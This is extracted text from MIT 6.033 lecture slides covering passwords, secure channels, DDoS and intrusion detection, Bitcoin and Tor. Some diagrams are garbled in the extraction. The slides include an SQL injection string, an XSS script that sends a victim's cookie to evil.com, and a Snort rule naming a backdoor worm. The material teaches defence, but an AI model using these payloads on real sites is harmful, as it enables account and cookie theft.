+question: what happens before S2 knows
+it’s the primary?
+S2 will act as backup
+(accept updates from S1, reject coordinator requests)
+rejected by S2
+question: what happens after S2 knows it’s
+the primary, but S1 also thinks it is?
+S1 won’t be able to act as primary
+(can’t accept client requests because it won’t get ACKs from S2)
+rejected by S1
+(can’t get ACK from S2)
+problem: what if view server fails?
+go to recitation tomorrow and find out!
+• Replicated state machines (RSMs) provide single-copy
+consistency: operations complete as if there is a single
+copy of the data, though internally there are replicas.
+• RSMs use a primary-backup mechanism for replication.
+The view server ensures that only one replica acts as the
+primary. It can also recruit new backups after servers fail.
+• To extend this model to handle view-server failures, we
+need a mechanism to provide distributed consensus;
+see tomorrow’s recitation (on Raft).
+MIT OpenCourseWare
+https://ocw.mit.edu
+.&omputeU6\stem(QJiQeeUiQJ
+Spring 201
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 20
+6.033 Spring 2018
+Lecture #20
+• Introduction to security
+• Threat models, policy
+• Guard model
+© Condé Nast. All rights reserved. This content is excluded from our Creative Commons license. For more
+information, see https://ocw.mit.edu/help/faq-fair-use.
+© Xudong Zheng. All rights reserved. This content is excluded from our Creative Commons license. For more information,
+see https://ocw.mit.edu/help/faq-fair-use.
+© Insider Inc. All rights reserved. This content is excluded from our Creative Commons license. For more
+what makes computer security
+special?
+why is security difficult?
+steps towards building a
+more secure system:
+1. be clear about goals (policy)
+2. be clear about assumptions
+(threat model)
+complete mediation: every request for
+resource goes through the guard
+server
+request
+guard
+resource
+principal
+(identifies client on
+server)
+authentication: is the principal who they claim to be?
+authorization: does principal have access to
+perform request on resource?
+what can go wrong with the guard
+model?
+sql injection demo
+username |
+email
+| public?
+karen
+| karen@fake.com | yes
+peter
+| peter@fake.com | yes
+katrina | no
+SELECT username, email FROM users WHERE
+username='<username>' AND public='yes'
+Let <username> = katrina' OR username='
+username='katrina' OR username='' AND
+public='yes'
+> cd /mit/bob/project
+> cat ideas.txt
+Hello world.
+...
+> mail alice@mit.edu < ideas.txt
+•
+Adversarial attacks are different from “normal” failures.
+They’re targeted, rarely random, and rarely independent.
+Just one successful attack can bring down a system.
+Securing a system starts by specifying our goals (policy)
+and assumptions (threat model).
+The guard model provides complete mediation. Even
+though things can still go wrong, systems that use this
+model avoid common pitfalls.
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 21
+6.033 Spring 2018
+Lecture #21
+• Principal Authentication via Passwords
+complete mediation: every request for
+resource goes through the guard
+(identiﬁes client on
+server)
+guard typically provides:
+authentication: is the principal who they claim to be?
+authorization: does principal have access
+to perform request on resource?
+server
+resource
+guard
+principal
+request
+Rank
+2011
+2012
+2013
+2014
+2015
+2016
+2017
+password password
+123456
+password
+12345678
+1234567
+12345
+qwerty
+abc123
+football
+monkey
+123456789
+123456789 123456789
+letmein
+111111
+1234
+1234567890
+dragon
+baseball
+trustno1
+iloveyou
+princess
+adobe123
+123123
+welcome
+login
+admin
+solo
+master
+sunshine
+photoshop
+1qaz2wsx
+ashley
+mustang
+121212
+starwars
+bailey
+access
+ﬂower
+passw0rd
+shadow
+michael
+654321
+jesus
+password1
+superman
+hello
+696969
+qwertyuiop
+hottie
+freedom
+qazwsx
+ninja
+azerty
+loveme
+whatever
+batman
+zaq1zaq1
+Football
+000000
+© Wikipedia. All rights reserved. This content is excluded from our Creative Commons license.
+For more information, see https://ocw.mit.edu/help/faq-fair-use.
+problem: users pick terrible passwords
+source: SplashData, via wikipedia
+username |  password
+dom      | fam1ly
+han      | dr1ftnNt0ky0
+roman    | Lamb0s4ever
+tej      | 31173h4ck3r
+check_password(username,  inputted_password):
+stored_password = accounts_table[ username]
+return
+stored_password ==  inputted_password
+problem: adversary with access to server can get passwords
+username |  hash(password)
+dom       | e5f3c4e1694c53218978fae2c302faf4a817ce7b
+han       | 365dab99ab03110565e982a76b22c4ff57137648
+roman     | ed0fa63cd3e0b9167fb48fa3c1a86d476c1e8b27
+tej       | 0e0201a89000fe0d9f30adec170dabce8c272f7c
+check_password (username, inputted_password):
+stored_hash = accounts_table[ username]
+inputted_hash = hash(inputted_password)
+stored_hash ==  inputted_hash
+problem: hashes are fast to compute, so adversary could
+quickly create a “rainbow table”
+username |  slow_hash(password)
+dom       | gamynjSAIeYZ4iOBT4uaO3r5ub8O
+han       | JXYWVPkpoQ6W1tbA21t6c66G4QUo
+roman     | Xn5U1QvQz5MGOzdfJWgF8OiDFv1q
+tej       | lo5WIidPPZePoSyMB2O.fUz3fLeZ
+inputted_hash = slow_hash(inputted_password)
+problem: adversary can still create rainbow tables for the
+most common passwords
+stored in plaintext
+username | salt
+| slow_hash(password | salt)
+dom      | LwVx6kO4SNY3jPVfOpfYe. | M4ayLRWuzU.sSQtjoteIrIjNXI4UX
+han      | UbDsytUST6d0cFpmuhWu.e | Y8ie/A18u9ymrS0FgVh9IOVx2Qe48
+roman     | CnfkXqUJz5C5OfucP/UKIu | 3GDJu07gk2iL7mFVquOzPt3L3IITe
+tej       | cBGohtI6BwsaVs0SAo0u7. | 8/v1Kl6rImUMYVw/.oGmA/BaRAlgC
+check_password (username, inputted_password)
+stored_hash = accounts_table[ username].hash
+salt = accounts_table[ username].salt
+inputted_hash = slow_hash(inputted_password |  salt)
+adversary would need a separate rainbow table for every
+possible salt
+how can we avoid transmitting the
+password over and over?
+once the client has been authenticated, the server will
+send it a “cookie”, which it can use to keep
+authenticating itself for some period of time
+cookie
+username/password
+cookie = {username,  expiration} ?
+problem: adversaries could easily create their own
+cookies
+cookie = {username,  expiration, H(username |  expiration)} ?
+problem: adversaries could still easily create their own
+server_key
+cookie = {username,  expiration,  server_key, H(username |
+expiration)} ?
+{username,  expiration, H(server_key |  username |  expiration)}
+how can we protect against phishing
+attacks, where an adversary tricks a
+user into revealing their password?
+must avoid sending the password to the server entirely,
+but still allow valid servers to authenticate users
+!
+challenge-response protocol
+ccfc38b071124374ea039ff8b40e83fbf4e80d92
+valid server
+dom      |  fam1ly
+tej      |  31173h4ck3r
+= H(fam1ly |  458643)
+server computes
+password is never sent directly
+H(fam1ly |  458643) and
+checks
+(random number)
+458653
+adversary-owned server
+|
+adversary only learns
+H(fam1ly |  458643); can’t
+recover the password from that
+adversary-owned servers (that don’t know
+passwords) won’t learn the password; client
+never sends password directly
+problems arise when the server stores (salted) hashes — as it should be
+doing — but there are challenge-response protocols that handle that case
+how do we initially set (bootstrap) or
+reset a password?
+are there better alternatives to
+passwords?
+• Using passwords securely takes some effort.  Storing
+salted hashes, incorporating session cookies, dealing
+with phishing, and bootstrapping are all concerns.
+• Thinking about how to use passwords provides more
+general lessons: consider human factors when
+designing secure systems, in particular.
+• There are always trade-offs. Many “improvements” on
+passwords add security, but also complexity, and typically
+decrease usability.
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 22
+6.033 Spring 2018
+Lecture #22
+• Combating network adversaries
+• Secure Channels
+• Signatures
+request
+principal
+(identifies client on
+server)
+server
+resource
+guard
+14:49:19.858386 2805536312us tsft -95dB noise antenna 1 5785 MHz 11a ht/40+ [bit 20] CF +QoS IP
+17.253.11.201.80 > 10.189.53.19.54191: Flags [.], seq 3088997:3090365, ack 0, win 124, options [nop,nop,TS
+val 295799082
+0x0000:
+0x0010:
+0x0020:
+0x0030:
+0x0040:
+0x0050:
+0x0060:
+0x0070:
+0x0080:
+0x0090:
+0x00a0:
+0x00b0:
+0x00c0:
+0x00d0:
+0x00e0:
+0x00f0:
+0x0100:
+0x0110:
+0x0120:
+0x0130:
+0x0140:
+0x0150:
+0x0160:
+0x0170:
+0x0180:
+0x0190:
+ecr 1238603892], length 1368: HTTP
+aaaa 0300 0000 0800 4500 058c 37fd 4000
+3b06 a4d9 11fd 0bc9 0abd 3513 0050 d3af
+f692 6b9d 0186 6995 8010 007c 60b6 0000
+0101 080a 11a1 892a 49d3 9874 626a 6563
+7473 2e6e 6962 2e6d 6574 6155 5808 00e3
+8ee3 5a89 29e3 5a50 4b01 021e 0314 0000
+0863 00b7 359b 4c5e bd8f e3c1 0900 00e9
+1200 0079 000c 0000 0000 0000 0000 40a4
+814c ab1c 0650 6179 6c6f 6164 2f68 696c
+6c64 6173 6832 2e61 7070 2f48 7355 4952
+6573 6f75 7263 6542 756e 646c 652e 6275
+6e64 6c65 2f68 7353 7570 706f 7274 4d61
+696e 2e73 746f 7279 626f 6172 6463 2f78
+7965 2d32 722d 456a 6b2d 7669 6577 2d38
+394e 2d70 532d 3437 647e 6970 6164 2e6e
+6962 2f72 756e 7469 6d65 2e6e 6962 5558
+0800 e38e e35a 8929 e35a 504b 0102 1e03
+1400 0008 0000 b735 9b4c 5cf6 7335 8500
+0000 8500 0000 7e00 0c00 0000 0000 0000
+0040 a481 b4b5 1c06 5061 796c 6f61 642f
+6869 6c6c 6461 7368 322e 6170 702f 4873
+5549 5265 736f 7572 6365 4275 6e64 6c65
+2e62 756e 646c 652f 6873 5375 7070 6f72
+744d 6169 6e2e 7374 6f72 7962 6f61 7264
+632f 7879 652d 3272 2d45 6a6b 2d76 6965
+772d 3839 4e2d 7053 2d34 3764 7e69 7061
+........E...7.@.
+;.........5..P..
+..k...i....|`...
+.......*I..tbjec
+ts.nib.metaUX...
+..Z.).ZPK.......
+.c..5.L^........
+...y..........@.
+.L...Payload/hil
+ldash2.app/HsUIR
+esourceBundle.bu
+ndle/hsSupportMa
+in.storyboardc/x
+ye-2r-Ejk-view-8
+9N-pS-47d~ipad.n
+ib/runtime.nibUX
+.....Z.).ZPK....
+.......5.L\.s5..
+......~.........
+.@......Payload/
+hilldash2.app/Hs
+UIResourceBundle
+.bundle/hsSuppor
+tMain.storyboard
+c/xye-2r-Ejk-vie
+w-89N-pS-47d~ipa
+14:15:57.156383 731851825us tsft -95dB noise antenna 0 2412 MHz 11g ht/20 26.0 Mb/s MCS 3 20 MHz lon GI greenfield BCC FEC
+[bit 20] CF +QoS IP dhcp-18-111-89-99
+.dyn.mit.edu.57061 > 17.154.66.156.https: Flags [P.], seq 0:517, ack 1, win 8192, length 517
+........E..-..@.
+@....oYc..B.....
+........P....8..
+...........Y.{]d
+jS....\.&.W2...x
+.........@2.<...
+...#:..........U
+WjJ.K.[88.]..&..
+.,.+.$.#.....0./
+.(.'.........=.<
+.5./............
+.p31-buy.itunes.
+apple.com.......
+................
+.3t.....0...h2.h
+2-16.h2-15.h2-14
+.spdy/3.1.spdy/3
+.http/1.1.......
+.....
+0x01a0:
+0x01b0:
+0x01c0:
+0x01d0:
+0x01e0:
+0x01f0:
+0x0200:
+0x0210:
+0x0220:
+0x0230:
+aaaa 0300 0000 0800 4500 022d 9fd8 4000
+4006 d8ea 126f 5963 119a 429c dee5 01bb
+f7f4 9d92 e59a 1614 5018 2000 ae38 0000
+1603 0102 0001 0001 fc03 0359 077b 5d64
+6a53 0208 0cde 5c0a 26e8 5732 151d c778
+16c3 d1cc d5e6 c8a1 b940 3220 3ce6 c3c9
+ccb5 f523 3ae1 bf92 cd1f 1ac9 efc4 b155
+576a 4af8 4bc9 5b38 38dd 5d0e 0026 00ff
+c02c c02b c024 c023 c00a c009 c030 c02f
+c028 c027 c014 c013 009d 009c 003d 003c
+0035 002f 0100 018d 0000 001d 001b 0000
+1870 3331 2d62 7579 2e69 7475 6e65 732e
+6170 706c 652e 636f 6d00 0a00 0800 0600
+1700 1800 1900 0b00 0201 0000 0d00 1200
+1004 0102 0105 0106 0104 0302 0305 0306
+0333 7400 0000 1000 3000 2e02 6832 0568
+322d 3136 0568 322d 3135 0568 322d 3134
+0873 7064 792f 332e 3106 7370 6479 2f33
+0868 7474 702f 312e 3100 0500 0501 0000
+0000 0012 0000 0017 0000 0015 00f7 0000
+0000 0000 0000 0000 0000 0000 0000 0000
+0000 0000 00
+14:05:50.087089 195784191us tsft bad-fcs -78dB signal -96dB noise antenna 1 5785 MHz 11a ht/40+ [bit 20]
+CF +QoS IP 18.111.23.61.64677 > 104.199.110.216.80: Flag
+s [P.], seq 1:323, ack 1, win 4136, options [nop,nop,TS val 605691701 ecr 1821306901], length 322: HTTP:
+GET /img/inj9/b/p0k/x6jl.png HTTP/1.1
+aaaa 0300 0000 0800 4500 0176 a863 4000
+4006 8fd3 126f 173d 68c7 6ed8 fca5 0050
+9d4a 295a 0fc9 838f 8018 1028 b54f 0000
+0101 080a 241a 1f35 6c8e f015 4745 5420
+2f69 6d67 2f69 6e6a 392f 622f 7030 6b2f
+7836 6a6c 2e70 6e67 2048 5454 502f 312e
+310d 0a48 6f73 743a 2069 6e6a 392e 6d6a
+742e 6c75 0d0a 4163 6365 7074 3a20 696d
+6167 652f 706e 672c 696d 6167 652f 7376
+672b 786d 6c2c 696d 6167 652f 2a3b 713d
+302e 382c 2a2f 2a3b 713d 302e 350d 0a41
+6363 6570 742d 4ce1 4d67 7561 6765 3a20
+656e 2d75 730d 0a43 6f6e 6e65 6374 696f
+6e3a 206b 6565 702d 616c 6976 650d 0a41
+6363 6570 742d 456e 636f 6469 6e67 3a20
+677a 6970 a18c 7b65 666c 6174 650d 0a55
+7365 722d 4167 656e 743a 204d 6f7a 696c
+6c61 2f35 2e30 2028 6950 686f 6e65 3b20
+4350 5520 6950 686f 6e65 204f 5320 3130
+5f33 5f31 206c 696b 6520 4d61 6320 4f53
+2058 2920 4170 706c 6557 6562 4b69 742f
+3630 332e 312e 3330 2028 4b48 544d 4c2c
+206c 696b 6520 4765 636b 6f29 204d 6f62
+696c 652f 3134 4533 3034 0d0a 0d0a
+........E..v.c@.
+@....o.=h.n....P
+.J)Z.......(.O..
+....$..5l...GET.
+/img/inj9/b/p0k/
+x6jl.png.HTTP/1.
+1..Host:.inj9.mj
+t.lu..Accept:.im
+age/png,image/sv
+g+xml,image/*;q=
+0.8,*/*;q=0.5..A
+ccept-L.Mguage:.
+en-us..Connectio
+n:.keep-alive..A
+ccept-Encoding:.
+gzip..{eflate..U
+ser-Agent:.Mozil
+la/5.0.(iPhone;.
+CPU.iPhone.OS.10
+_3_1.like.Mac.OS
+.X).AppleWebKit/
+603.1.30.(KHTML,
+.like.Gecko).Mob
+ile/14E304....
+14:05:29.947459 104653458us tsft -70dB signal -92dB noise antenna 0 2412 MHz 11g ht/20 39.0 Mb/s MCS 10
+20 MHz lon GI mixed BCC FEC [bit 20] CF +QoS IP 10.189.6.135.5353 > 224.0.0.251.5353: 0*- [0q] 2/0/3
+(Cache flush) PTR Bobs-iPhone.local., (Cache flush) PTR Bobs-iPhone.local. (217)
+aaaa 0300 0000 0800 4500 00f5 2053 0000
+ff11 a865 0abd 0687 e000 00fb 14e9 14e9
+00e1 5867 0000 8400 0000 0002 0000 0003
+0137 0135 0144 0133 0139 0130 0138 0133
+0135 0135 0139 0144 0144 0141 0143 0130
+0130 0130 0130 0130 0130 0130 0130 0130
+0130 0130 0130 0130 0130 0138 0145 0146
+0369 7036 0461 7270 6100 000c 8001 0000
+0078 0015 0d44 3139 8b64 432d 6950 686f
+6e65 056c 6f63 616c 0003 3133 3501 3603
+3138 3902 3130 0769 6e2d 6164 6472 c050
+000c 8001 0000 0078 0002 c060 c00c 002f
+8001 0000 0078 0006 c00c 0002 0008 c075
+002f 8001 0000 0078 0006 c075 0002 0008
+0000 2905 a000 0011 9400 1200 0400 0e00
+256e 8dc1 7d01 b16c 8dc1 7d01 b1
+........E....S..
+...e............
+..Xg............
+.7.5.D.3.9.0.8.3
+.5.5.9.D.D.A.C.0
+.0.0.0.0.0.0.0.0
+.0.0.0.0.0.8.E.F
+.ip6.arpa.......
+.x.....Bobs-iPho
+ne.local..135.6.
+189.10.in-addr.P
+.......x...`.../
+.....x.........u
+./.....x...u....
+..).............
+%n..}..l..}..
+confidentiality: adversary cannot learn message contents
+integrity: adversary cannot tamper with message contents
+(if they do, client and/or server will detect it)
+encrypt(key, message) → ciphertext
+decrypt(key, ciphertext) → message
+encrypt(34fbcbd1, “hello, world”) = 0x47348f63a67926cd393d4b93c58f78c
+decrypt(34fbcbd1, “0x47348f63a67926cd393d4b93c58f78c”) = hello, world
+property: given the ciphertext, it is (virtually) impossible to
+obtain the message without knowing the key
+ciphertext
+adversary can’t determine message, but might be able to cleverly alter
+ciphertext so that it decrypts to a different message
+ciphertext, hash(ciphertext)
+no good — if the adversary changes ciphertext, it can also (correctly)
+update the hash
+MAC(key, message) → token
+MAC(34fbcbd1, “hello, world”) = 0x59cccc95723737f777e62bc756c8da5c
+property: given the message, it is (virtually) impossible to
+obtain the token without knowing the key
+(it is also impossible to go in the reverse direction)
+alice
+bob
+c = encrypt(k,
+h = MAC(k, m)
+m)
+m = decrypt(k, c)
+MAC(k, m) == h ?
+c | h
+c = encrypt(k, m | seq)
+h = MAC(k, m | seq)
+m | seq = decrypt(k, c)
+MAC(k, m | seq) == h ?
+eve
+problem: reflection attacks
+(adversary could intercept a message, re-send it at a later time in the opposite direction)
+ca = encrypt(ka, ma | seqa)
+ha = MAC(ka, ma | seqa)
+ca | ha
+ma | seqa = decrypt(ka, ca)
+MAC(ka, ma | seqa) == ha ?
+cb = encrypt(kb, mb | seqb)
+hb = MAC(kb, mb | seqb)
+cb | hb
+mb | seqb = decrypt(kb, cb)
+MAC(kb, mb | seqb) == hb ?
+problem: how do the parties know the keys?
+known: p (prime), g
+property: given gr mod p, it is (virtually) impossible to
+determine r even if you know g and p
+pick random a
+pick random b
+ga mod p
+gb mod p
+calculate
+(gb mod p)a mod p
+(ga mod p)b mod p
+key = gab mod p
+(gx mod p)y mod p = (gy mod p)x mod p = gxy mod p
+pick random e
+ge mod p
+k2 = (ge)b mod p
+k1 = (ge)a mod p
+eve can calculate
+k1 and k2
+encrypt(k1, m)
+decrypt m
+encrypt(k2, m)
+problem: alice and bob don’t know they’re not
+communicating directly
+cryptographic signatures
+allow users to verify identities using public-key cryptography
+users generate key pairs
+the two keys in the pair are related mathematically
+{public_key, secret_key}
+sign(secret_key, message) → sig
+verify(public_key, message, sig) → yes/no
+property: it is (virtually) impossible to compute sig without
+secret_key
+TLS handshake
+client
+ClientHello {version, seqc, session_id, cipher suites, compression func}
+ServerHello {version, seqs, session_id, cipher suite, compression func}
+{server certificate, CA certificates}
+ServerHelloDone
+client verifies authenticity of server
+ClientKeyExchange {encrypt(server_pub_key, pre_master_secret)}
+compute
+master_secret = PRF(pre_master_secret, “master secret”, seqc | seqs)
+key_block = PRF(master_secret, “key expansion”, seqc | seqs)
+= {client_MAC_key,
+server_MAC_key,
+client_encrypt_key,
+server_encrypt_key,
+...}
+Finished {sign(client_MAC_key, encrypt(client_encrypt_key,
+MAC(master_secret, previous_messages)))}
+Finished {sign(server_MAC_key, encrypt(server_encrypt_key,
+• Secure channels protect us from adversaries that can
+observer and tamper with packets in the network.
+• Encrypting with symmetric keys provides secrecy, and
+using MACs provides integrity. Diffie-Hellman key
+exchange lets us exchange the symmetric key securely.
+• To verify identities, we use public-key cryptography and
+cryptographic signatures. We often distribute public
+keys with certificate authorities, though this method is
+not perfect.
+MIT OpenCourseWare
+https://ocw.mit.edu
+.&omputeU6\stem(QJiQeeUiQJ
+Spring 201
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 23
+6.033 Spring 2018
+Lecture #23
+• Combating network adversaries
+• DDoS attacks
+• Intrusion Detection
+Last time
+request
+principal
+(identifies client on
+server)
+server
+resource
+guard
+attacker’s goal
+observe or tamper with packets
+This time
+prevent legitimate access to an Internet resource
+method: DDoS attacks
+congest the service enough to make it unavailable
+botnets: large collections of compromised
+machines controlled by an attacker.
+make DDoS attacks much easier to mount
+<script> document.location = 'http://evil.com/blah.cgi?cookie=' + document.cookie; </script>
+XSS: if this script is executed on a victim’s
+machine, the attacker will get the victim’s cookie
+C&C server
+example command:
+dos <IP>
+…
+compromised machines
+(~100,000 of them)
+source: http://en.wikipedia.org/wiki/File:Botnet.svg
+© Tom-b from Wikipedia. All rights reserved. This content is excluded from our Creative Commons
+license. For more information, see https://ocw.mit.edu/help/faq-fair-use.
+network intrusion detection systems (NIDS):
+attempt to detect network attacks so that users
+can then prevent them (detection is the first
+step to prevention)
+alert tcp $EXTERNAL_NET any -> $HOME_NET 7597
+(msg:"MALWARE-BACKDOOR QAZ Worm Client Login access";
+flow:to_server,established; content:"qazwsx.hsq";
+metadata:ruleset community; reference:mcafee,98775;
+classtype:misc-activity; sid:108; rev:11;)
+for each packet:
+search packet for “root”
+problem: string might be split across packets
+stream = []
+add packet data to stream
+search stream for “root”
+problem: packets might arrive out of order
+get sequence number
+add to stream in the correct order
+problem: this is more difficult that it looks on the slide,
+and requires keeping a lot of state
+problem 2: it doesn’t even work
+attacker
+receiver
+5 hops
+15 hops
+NIDS
+seq=1: [ r ]
+seq=1: [ r ] or [ n ]
+[ r ] TTL=23 seq=1
+[ n ] TTL=17 seq=1
+X
+received by NIDS,
+not by receiver,
+because of TTL
+seq=2: [ o ] or [ i ]
+seq=2: [ o ]
+[ o ] TTL=21 seq=2
+[ i ] TTL=15 seq=2
+seq=3: [ o ]
+[ o ] TTL=20 seq=3
+seq=4: [ c ] or [ t ]
+seq=4: [ t ]
+[ c ] TTL=19 seq=4
+[ t ] TTL=27 seq=4
+additional challenge:
+some DDoS attacks mimic legitimate traffic
+GET largeFile.zip
+!
+victim’s
+webserver
+DO bigQuery
+SYN
+SYN-ACK
+ACK
+TCP handshake
+store state
+connected!
+Normal ACKs
+seq=1
+seq=2
+seq=3
+seq=4
+seq=5
+seq=6
+seq=7
+ack=1
+ack=2
+ack=3
+“Optimistic” ACKs
+victim will quickly saturate its own
+links, in some sense DoSing itself
+DNS request: src=1.2.3.4
+DNS nameservers
+(preferably DNSSEC-
+enabled)
+DNS response: dst=1.2.3.4
+DDoS traffic doesn’t even
+come from attacker-
+owned machines!
+victim’s IP:
+1.2.3.4
+attackers can also mount attacks by
+controlling routers
+© ox edia,
+nc. All rights reserved. This content is excluded from our Creative Commons license. For more
+information, see https://ocw.mit.edu/help/faq-fair-use.
+• DDoS attacks prevent legitimate access to Internet
+services. Secure channels won’t help us here. Botnets
+make DDoS attacks very practical to mount.
+• DDoS attacks are difficult to prevent because they are
+difficult to detect. Signature-matching and anomaly-
+detection help, but have their own challenges, and are
+sometimes evadable. Moreover, DDoS traffic can mimic
+legitimate traffic.
+• Network attacks are particularly devastating when parts of
+the network infrastructure are attacked (e.g., DDoSing
+the DNS root zone, making fake BGP announcements).
+MIT OpenCourseWare
+https://ocw.mit.edu
+.&omputeU6\stem(QJiQeeUiQJ
+Spring 201
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 24
+6.033 Spring 2018
+Lecture #24
+• Anonymity and Digital Currency
+server
+Previous Lectures
+resource
+guard
+principal
+(identifies client on
+server)
+request
+Bitcoin and Tor
+two technologies that deal, either directly or
+somewhat-tangentially, with anonymity
+digital currency
+currency
+decentralized currency
+can we avoid having a centralized bank?
+problem: easily forgeable
+I, Karen,
+give Mark
+one coin
+Karen
+Mark
+problem: replay attacks
+!
+use digital signatures
+Karen signs the message with her secret key
+coin 18723
+use sequence numbers
+(serial numbers)
+problem: how does Mark know that Karen
+owns coin 18723?
+coin 18723!
+broadcast transactions
+everyone in the network keeps a log of all transactions
+(a “decentralized, public log”)
+For ordering, each transaction will contain a hash of the transaction that came before it
+Pete
+log
+problem: what if Katrina tries to spend with Mark and
+Pete at the same time?
+(before either party has a chance to publish the transaction)
+Katrina
+I, Katrina,
+give Pete
+coin 47289!
+idea: get consensus from “enough” of the network — let’s
+say 51% — before verifying the transaction
+problem: Sybil Attacks
+can be solved by using strong identities, but we want to be anonymous
+I, Karen, want
+to give Pete
+coin 09825
+Mark uses his log to verify that Karen owns coin 09825, and
+then sets about solving a proof-of-work to validate this
+transaction
+Once he solves it, Mark broadcasts the transaction along with
+the solution to the rest of the network
+in reality, everyone in the network is competing to
+validate the transaction first
+Karen -> Mark, 09825
+Howie -> Muriel, 78123
+Pete -> Sam, 140924
+block of (pending) transactions
+typically, users will verify a block of transactions at once, rather
+than one transaction at a time
+since each block of transactions includes a hash that points to
+the previous block, we refer to the log as the blockchain
+blockchain
+If multiple users “win” the competition at (roughly) the same
+time, the blockchain will fork
+idea: Katrina tries to validate a block that
+includes both of those transactions
+won’t work — other users will examine the block and spot inconsistencies
+idea: Katrina tries to get both transactions
+validated on the network
+won’t work — eventually network will confirm only one
+Katrina’
+give Katrina’
+coin 47289
+idea: Katrina tries to spend a coin with Pete and herself
+(Katrina’ is a Sybil of Katrina)
+Katrina would need a lot of compute power to pull this off
+•
+Bitcoin is a decentralized digital currency.  Being
+decentralized means that there is no bank; in Bitcoin,
+everyone is the bank.
+Bitcoin provides a distributed public log called the
+blockchain that can be used for purposes other than
+digital currency.  It uses proofs-of-work to prevent Sybil
+Attacks, since strong identities won’t work.
+In theory, users of Bitcoin are anonymous; in practice,
+it’s not clear how true that is.
+Mark (and rest
+of network)
+updates logs
+Mark rejects this transaction
+because of info in log
+double-spending: suppose Katrina tries to spend coin
+47289 with two different people
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 25
+6.033 Spring 2018
+Lecture #25
+• Anonymity
+• Tor
+Bitcoin and Tor
+two technologies that deal, either directly or
+somewhat-tangentially, with anonymity
+encryption with public keys
+Alice’s key pair
+Bob’s key pair
+{PKA, SKA}
+{PKB, SKB}
+Alice encrypts messages to Bob with his public key;
+Bob decrypts the messages with his secret key
+encrypt(PKB, m) = c
+decrypt(SKB, c) = m
+{PKS, SKS}
+Alice
+S
+from:A
+to:S
+XXXXXX
+problem: header links Alice to S
+Tor’s goal
+provide anonymity — only Alice should know
+that she is communicating with the server S
+- no entity in the network can receive a
+packet from Alice and send it directly to S
+- no entity in the network should keep state
+that links Alice to S
+- data should not appear the same across
+multiple packets
+things to avoid
+- no packet should say “from: Alice, to: S”
+A -> S
+P
+to:P
+XXXXX
+from:P
+problem: P knows that Alice is communicating with S
+- no entity in the network should receive a
+5: P1
+5: A,P2
+5: P1,P3
+5: P2,S
+P1
+P2
+P3
+to:P1
+(the circuit ID would also
+be included and
+encrypted, perhaps with
+some shared public key)
+from:P1
+to:P2
+from:P2
+to:P3
+from:P3
+problem: an adversary with multiple vantage points
+can observe the same data traveling from Alice to S
+XXX
+(the circuit ID would
+also be included and
+encrypted)
+1. Alice adds layers of encryption to her packet
+= encrypted with P3’s public key, etc.
+2. P1 strips off one layer of encryption and edits the header
+3. P2 strips off one layer of encryption and edits the header
+4. P3 strips off one layer of encryption and edits the header
+5. P3 sends the packet to S
+-
+!
+no packet should say “from: Alice, to: S”
+send i
+no entity in the network should receive a packet from Alice and
+t d
+ly to S
+irect
+no entity in the network should keep state that links Alice to S
+data should not appear the same across multiple packets
+https://www.torproject.org/docs/faq.html.en
+•
+Tor provides anonymity for users, preventing attackers
+from linking a sender to its receiver.
+There are still ways to attack Tor, namely by correlating
+traffic from various points in the network.
+Both Tor and Bitcoin (last lecture) deal, at least
+somewhat, with anonymity. But more importantly, they
+solve interesting technical problems and use
+cryptography (and other techniques) in clever ways.
+Understanding how they work and why they’re used will
+give you a better sense of how secure you are online.
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 26
+6.033 Spring 2018
+Lecture #26
+Policy vs. Mechanism
+Previous Lectures
+net neutrality
+2015 FCC ruling prohibits three things:
+ISPs can’t block access to legal content, applications,
+1. blocking
+services, or non-harmful devices
+ISPs can’t impair or degrade traffic on the basis of
+2. throttling
+content, applications, services, or non-harmful devices
+ISPs cannot favorite some lawful traffic over other
+3. paid prioritization
+lawful traffic in exchange for “consideration of any
+kind”
+ISPs can regulate the flow of traffic to and
+from directly connected networks
+(Comcast can charge you more money for a faster connection to their network)
+the GDPR is a measure to protect users from data breaches.
+it’s based around many principles, including
+organizations must request consent in clear and plain
+1. consent
+language, and it must be easy to withdraw consent
+organizations must allow subjects to access their data,
+2. access
+transfer it to other services, and erase it
+organizations should only keep the data that is
+3. minimization
+absolutely necessary
+these regulations apply to companies that are processing
+the data of EU subjects, regardless of whether the
+company is based in the EU
+overall, the regulations advocate for privacy by design
+© Oath Tech Network. All rights reserved. This content is excluded from our Creative Commons license. For more
+information, see https://ocw.mit.edu/help/faq-fair-use.
+source: https://techcrunch.com/2018/04/17/facebook-gdpr-changes/
+where to go from here
+6.828 - Operating Systems
+6.829 - Computer Networks
+6.830/6.814 - Database Systems
+more systems
+6.858 - Computer Systems Security
+6.857 - Network and Computer Security
+6.875 - Cryptography and Cryptanalysis
+more math
+6.892/MAS.S62 - Cryptocurriencies
+the most natural
+6.824 - Distributed Systems
+follow-up to 6.033
+6.826 - Principles of Computer Systems
+6.852 - Distributed Algorithms
+6.903 - Intellectual Property
+6.904 - Ethics for Engineers
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
